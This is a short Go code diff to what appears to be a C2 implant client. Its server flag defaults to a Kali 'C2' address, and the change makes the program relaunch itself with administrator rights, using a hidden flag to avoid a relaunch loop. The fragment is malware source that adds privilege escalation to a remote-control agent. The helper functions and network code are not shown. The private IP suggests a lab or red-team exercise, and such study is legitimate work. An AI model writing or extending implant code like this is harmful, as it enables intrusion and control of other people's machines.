@@ -12,7 +12,15 @@ const quicPort = 443
 
 func main() {
 	remote := flag.String("server", "192.168.204.128", "kali C2 주소")
+	retried := flag.Bool("elevated", false, "내부용: 재실행 루프 방지")
 	flag.Parse()
+	if needsElevation(isElevated(), *retried) {
+		if err := elevate(); err != nil {
+			log.Printf("elevation failed, continuing unelevated: %v", err)
+		} else {
+			return // 관리자 인스턴스가 이어받음
+		}
+	}
 	ip := net.ParseIP(*remote)
 	if ip == nil {
 		log.Fatalf("bad server ip: %s", *remote)
